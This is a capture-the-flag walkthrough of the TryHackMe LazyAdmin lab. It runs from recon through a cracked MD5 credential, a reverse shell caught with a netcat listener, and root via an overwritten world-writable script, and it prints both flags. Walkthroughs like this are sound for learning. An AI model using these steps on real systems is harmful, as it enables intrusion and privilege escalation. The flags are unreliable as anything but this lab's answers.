@@ -1,0 +1,200 @@
+Walktrough LazyAdmin THM
+
+ip = 10.114.163.184
+
+nmap = ┌──(new㉿kali)-[~/lazyadmin]
+└─$ nmap -sV 10.114.163.184
+Starting Nmap 7.98 ( https://nmap.org ) at 2026-04-09 09:30 +0200
+Nmap scan report for 10.114.163.184
+Host is up (0.030s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.8 (Ubuntu Linux; protocol 2.0)
+80/tcp open  http    Apache httpd 2.4.18 ((Ubuntu))
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 10.92 seconds
+
+┌──(new㉿kali)-[~/lazyadmin]
+└─$ 
+
+gobuster to see if its any directories left open = ┌──(new㉿kali)-[~/lazyadmin]
+└─$ gobuster dir -u http://10.114.163.184 -w ../Desktop/big.txt -x php,txt,html                                              
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.114.163.184
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                ../Desktop/big.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Extensions:              php,txt,html
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+.htpasswd            (Status: 403) [Size: 279]
+.htaccess.txt        (Status: 403) [Size: 279]
+.htaccess            (Status: 403) [Size: 279]
+.htaccess.html       (Status: 403) [Size: 279]
+.htaccess.php        (Status: 403) [Size: 279]
+.htpasswd.txt        (Status: 403) [Size: 279]
+.htpasswd.html       (Status: 403) [Size: 279]
+.htpasswd.php        (Status: 403) [Size: 279]
+content              (Status: 301) [Size: 318] [--> http://10.114.163.184/content/]
+index.html           (Status: 200) [Size: 11321]
+server-status        (Status: 403) [Size: 279]
+Progress: 81876 / 81876 (100.00%)
+===============================================================
+Finished
+===============================================================
+Checkout content while also running nikto:
+
+──(new㉿kali)-[~/lazyadmin]
+└─$ nikto -h http://10.114.163.184                                                                                           
+- Nikto v2.6.0
+---------------------------------------------------------------------------
++ Your Nikto installation is out of date.
++ Target IP:          10.114.163.184
++ Target Hostname:    10.114.163.184
++ Target Port:        80
++ Platform:           Linux/Unix
++ Start Time:         2026-04-09 09:41:42 (GMT2)
+---------------------------------------------------------------------------
++ Server: Apache/2.4.18 (Ubuntu)
++ No CGI Directories found (use '-C all' to force check all possible dirs). CGI tests skipped.
++ [999984] /: Server may leak inodes via ETags, header found with file /, inode: 2c39, size: 59878d86c765e, mtime: gzip. See: https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2003-1418
++ [013587] /: Suggested security header missing: permissions-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Permissions-Policy
++ [013587] /: Suggested security header missing: strict-transport-security. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security
++ [013587] /: Suggested security header missing: x-content-type-options. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Content-Type-Options
++ [013587] /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy
++ [013587] /: Suggested security header missing: content-security-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP
++ [600050] Apache/2.4.18 appears to be outdated (current is at least 2.4.66).
++ [999990] OPTIONS: Allowed HTTP Methods: GET, HEAD, POST, OPTIONS .
++ [003584] /icons/README: Apache default file found. See: https://www.vntweb.co.uk/apache-restricting-access-to-iconsreadme/
++ [007342] /: X-Frame-Options header is deprecated and was replaced with the Content-Security-Policy HTTP header with the frame-ancestors directive. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/X-Frame-Options
++ [007352] /: The X-Content-Type-Options header is not set. This could allow the user agent to render the content of the site in a different fashion to the MIME type. See: https://www.netsparker.com/web-vulnerability-scanner/vulnerabilities/missing-content-type-header/
++ 8113 requests: 16 errors and 11 items reported on the remote host
++ End Time:           2026-04-09 09:51:21 (GMT2) (579 seconds)
+---------------------------------------------------------------------------
++ 1 host(s) tested
+
+Nothing really intresting here so I ran gobuster on content and found these:
+_themes              (Status: 301) [Size: 326] [--> http://10.114.163.184/content/_themes/]
+as                   (Status: 301) [Size: 321] [--> http://10.114.163.184/content/as/]
+attachment           (Status: 301) [Size: 329] [--> http://10.114.163.184/content/attachment/]
+changelog.txt        (Status: 200) [Size: 18013]
+images               (Status: 301) [Size: 325] [--> http://10.114.163.184/content/images/]
+inc                  (Status: 301) [Size: 322] [--> http://10.114.163.184/content/inc/]
+index.php            (Status: 200) [Size: 2200]
+js                   (Status: 301) [Size: 321] [--> http://10.114.163.184/content/js/]
+license.txt          (Status: 200) [Size: 15410]
+Progress: 81876 / 81876 (100.00%)
+===============================================================
+Finished
+===============================================================
+
+very much to read trough and it said it was multiple ways of getting accsess, so i will just do the first i find.
+I want trough content/inc and found a file name mysql_backup. bingo. 
+username : manager
+password : md5hash : 42f749ade7f9e195bf475f37a44cafcb
+
+Will use john to try to crack the hash:
+┌──(new㉿kali)-[~/lazyadmin]
+└─$ john --format=raw-md5 --wordlist= ../Desktop/rockyou.txt hash.txt
+
+and found Password123. there you go!
+Now to log on: I go to content/as and use manager and Passwrod123 
+
+Now use a revese shell where i upload a revese shell in the ads scetion. Using nc :
+┌──(new㉿kali)-[~/lazyadmin]
+└─$ nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [192.168.185.201] from (UNKNOWN) [10.114.163.184] 47780
+Linux THM-Chal 4.15.0-70-generic #79~16.04.1-Ubuntu SMP Tue Nov 12 11:54:29 UTC 2019 i686 i686 i686 GNU/Linux
+ 13:03:44 up  2:34,  0 users,  load average: 0.00, 0.00, 0.00
+USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+/bin/sh: 0: can't access tty; job control turned off
+$ ls
+bin
+boot
+cdrom
+dev
+etc
+home
+initrd.img
+initrd.img.old
+lib
+lost+found
+media
+mnt
+opt
+proc
+root
+run
+sbin
+snap
+srv
+sys
+tmp
+usr
+var
+vmlinuz
+vmlinuz.old
+$ 
+
+and then i find the first flag: $ cd home
+$ ls
+itguy
+$ cd itguy
+$ ls
+Desktop
+Documents
+Downloads
+Music
+Pictures
+Public
+Templates
+Videos
+backup.pl
+examples.desktop
+mysql_login.txt
+user.txt
+$ cat user.txt
+THM{63e5bce9271952aad1113b6f1ac28a07}
+$       
+
+Now i want to find the sudo flag. I first check what i can run as sudo using sudo -l: 
+$ sudo -l
+Matching Defaults entries for www-data on THM-Chal:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User www-data may run the following commands on THM-Chal:
+    (ALL) NOPASSWD: /usr/bin/perl /home/itguy/backup.pl
+$ cat /home/itguy/backup.pl
+#!/usr/bin/perl
+
+system("sh", "/etc/copy.sh");
+$ 
+
+Checking the rights : system("sh", "/etc/copy.sh");
+$ ls -la /etc/copy.sh
+-rw-r--rwx 1 root root 81 Nov 29  2019 /etc/copy.sh
+$ 
+$ echo 'chmod +s /bin/bash' > /etc/copy.sh
+$ sudo /usr/bin/perl /home/itguy/backup.pl
+$ /bin/bash -p
+whoami
+root
+
+cd root
+ls
+root.txt
+cat root.txt
+THM{6637f41d0177b6f37cb20d775124699f}
+
+And there you go ! 
